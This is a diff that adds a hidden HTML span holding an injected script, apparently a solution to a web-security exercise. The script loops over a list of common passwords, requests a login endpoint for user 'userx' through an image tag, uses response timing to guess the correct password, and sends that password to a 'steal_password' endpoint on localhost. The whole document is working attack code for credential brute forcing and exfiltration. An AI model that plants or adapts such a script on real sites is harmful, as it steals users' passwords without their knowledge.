@@ -1,0 +1,33 @@
+<span style='display:none'>
+  <Img id='test'/>
+  <Script>
+    var dictionary = [`password`, `123456`, ` 12345678`, `dragon`, `1234`, `qwerty`, `12345`];
+    var index = 0;
+    var test = document.getElementById(`test`);
+    var target_index = 0;
+    var success_time = 0;
+    test.onerror = () => {
+      var end = new Date();
+      
+      if ((end - start) > success_time) {
+	target_index = index - 1;
+        success_time = end - start;
+      }
+
+      start = new Date();
+      if (index < dictionary.length) {
+      	test.src = `/get_login?username=userx&password=${dictionary[index]}`;
+      } else {
+	fetch(
+	  `http://localhost:3000/steal_password?` +
+	  `password=${encodeURIComponent(dictionary[target_index])}` +
+	  `&timeElapsed=${success_time}`
+	);
+      }
+      index += 1;
+    };
+    var start = new Date();
+    test.src = `/get_login?username=userx&password=${dictionary[index]}`;
+    index += 1;
+  </Script>
+</span>
